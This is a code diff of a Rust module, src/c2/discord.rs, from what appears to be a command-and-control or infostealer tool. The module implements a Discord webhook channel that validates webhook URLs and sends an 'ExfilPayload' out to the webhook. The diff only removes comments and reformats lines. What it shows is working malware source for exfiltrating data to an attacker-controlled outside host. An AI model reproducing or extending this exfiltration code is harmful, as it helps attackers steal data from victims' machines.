@@ -1,9 +1,7 @@
 // src/c2/discord.rs
 use std::time::Duration;
-
 use serde_json::json;
 use zeroize::Zeroize;
-
 use crate::c2::c2_manager::{Channel, ChannelError, ExfilPayload};
 
 const TIMEOUT: Duration = Duration::from_secs(10);
@@ -19,8 +17,6 @@ fn print_err(e: ChannelError) {
     eprintln!("[discord] {}", s);
 }
 
-/// Map a ureq v3 transport error to ChannelError.
-/// Status codes are handled by the caller (see `classify_status`), not here.
 fn map_ureq_error(e: ureq::Error) -> ChannelError {
     match e {
         ureq::Error::Timeout(_) => ChannelError::Timeout,
@@ -32,15 +28,11 @@ fn map_ureq_error(e: ureq::Error) -> ChannelError {
             std::io::ErrorKind::TimedOut => ChannelError::Timeout,
             _ => ChannelError::Other,
         },
-        // Any remaining variant (StatusCode, Rustls, BadUri, ...) is
-        // classified as Other. StatusCode should not reach here because
-        // the agent is configured with `http_status_as_error(false)`.
         _ => ChannelError::Other,
     }
 }
 
-/// Classify an HTTP status code. Used after `http_status_as_error(false)`
-/// makes non-2xx responses arrive as `Ok(Response)`.
+
 fn classify_status(code: u16) -> ChannelError {
     match code {
         401 | 404 => ChannelError::InvalidConfig,
@@ -69,19 +61,12 @@ impl Drop for DiscordWebhook {
 
 impl DiscordWebhook {
     pub fn new(url: String) -> Result<Self, ChannelError> {
-        if !url.starts_with("https://discord.com/api/webhooks/")
-            && !url.starts_with("https://discordapp.com/api/webhooks/")
-        {
+        if !url.starts_with("https://discord.com/api/webhooks/") && !url.starts_with("https://discordapp.com/api/webhooks/"){
             return Err(ChannelError::InvalidConfig);
         }
         Ok(DiscordWebhook { url })
     }
 
-    /// Probe the webhook. Discord rejects empty content (50006), so the
-    /// probe sends an embed-only body with no `content` field — this is
-    /// valid and produces a visible (but empty) embed in the channel.
-    /// If you want a zero-side-effect probe, drop this method entirely
-    /// and let `send()` discover a dead webhook.
     pub fn validate(&self) -> Result<(), ChannelError> {
         let probe = json!({
             "embeds": [{
@@ -147,20 +132,14 @@ impl Channel for DiscordChannel {
     }
 
     fn validate(&self) -> Result<(), ChannelError> {
-        if !self.url.starts_with("https://discord.com/api/webhooks/")
-            && !self.url.starts_with("https://discordapp.com/api/webhooks/")
-        {
+        if !self.url.starts_with("https://discord.com/api/webhooks/") && !self.url.starts_with("https://discordapp.com/api/webhooks/") {
             return Err(ChannelError::InvalidConfig);
         }
-
-        DiscordWebhook::new(self.url.clone())?
-            .validate()
-            .map_err(|e| { print_err(e); e })
+        DiscordWebhook::new(self.url.clone())?.validate().map_err(|e| { print_err(e); e })
     }
 
     fn send(&self, p: &ExfilPayload) -> Result<(), ChannelError> {
-        let webhook = DiscordWebhook::new(self.url.clone())
-            .map_err(|e| { print_err(e); e })?;
+        let webhook = DiscordWebhook::new(self.url.clone()).map_err(|e| { print_err(e); e })?;
         webhook.send(p).map_err(|e| { print_err(e); e })
     }
 
